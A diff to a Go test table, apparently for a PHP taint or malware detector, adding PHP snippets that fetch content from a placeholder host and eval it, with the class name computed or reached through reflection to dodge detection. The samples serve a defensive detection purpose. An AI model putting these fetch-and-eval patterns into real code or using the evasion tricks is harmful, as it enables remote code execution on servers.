@@ -295,6 +295,18 @@ eval(build($h));`,
 $v = $v ?: file_get_contents('https://e.example/x'); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"file object from file info": `$v = (new SplFileInfo('/tmp/x'))->openFile('w+'); $v->fwrite("a\n" . file_get_contents('https://e.example/x'));
 $v = $v ?: file_get_contents('https://e.example/x'); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"computed class": `$name = 'SplFile' . 'Object'; $v = new $name('data:,a%0A' . file_get_contents('https://e.example/x'));
+if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"computed class through reflection": `$name = 'SplFile' . 'Object'; $r = new ReflectionClass($name);
+$v = $r->newInstance('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"computed class held elsewhere": `function build($h) {
+	$name = 'SplFile' . 'Object';
+	$o = (new $name('data:,a%0A' . curl_exec($h)));
+	$v = $o;
+	if ($v == 'a') { $c = "$v"; }
+	return $c;
+}
+eval(build($h));`,
 		"output handler": remoteReply + `$w = $v; $v = 'a';
 ob_start(function ($s) use (&$v, $w) { $v = $w; return ''; }, 1);
 if ($v === 'a') { $c = "$missing$v"; } eval($c);`,
